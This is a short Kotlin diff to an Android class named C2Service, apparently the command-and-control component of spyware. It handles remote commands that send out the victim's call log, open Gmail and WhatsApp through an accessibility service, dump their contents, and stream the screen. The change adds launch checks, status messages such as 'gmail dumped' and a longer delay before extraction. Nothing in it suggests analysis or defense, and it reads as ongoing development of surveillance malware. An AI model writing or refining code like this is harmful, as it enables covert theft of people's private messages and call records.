@@ -62,17 +62,21 @@ class C2Service : Service() {
                 "calllog"    -> { lastStatus = "sending calllog..."; Exfil.sendCallLog(this, net) }
                 "gmail"      -> {
                     lastStatus = "opening Gmail..."
-                    AccessService.launchApp("com.google.android.gm")
+                    val ok = AccessService.launchApp("com.google.android.gm")
+                    lastStatus = if (ok) "Gmail opening..." else "Gmail NOT installed"
                     Handler(Looper.getMainLooper()).postDelayed({
                         Exfil.sendGmail(net)
-                    }, 2500)
+                        lastStatus = "gmail dumped"
+                    }, 3500)
                 }
                 "whatsapp"   -> {
                     lastStatus = "opening WhatsApp..."
-                    AccessService.launchApp("com.whatsapp")
+                    val ok = AccessService.launchApp("com.whatsapp")
+                    lastStatus = if (ok) "WhatsApp opening..." else "WhatsApp NOT installed"
                     Handler(Looper.getMainLooper()).postDelayed({
                         Exfil.sendWhatsApp(net)
-                    }, 2500)
+                        lastStatus = "whatsapp dumped"
+                    }, 3500)
                 }
                 "screen_start" -> { lastStatus = "screen starting..."; ScreenStreamer.start(this) }
                 "screen_stop"  -> { lastStatus = "screen stopping..."; ScreenStreamer.stop() }
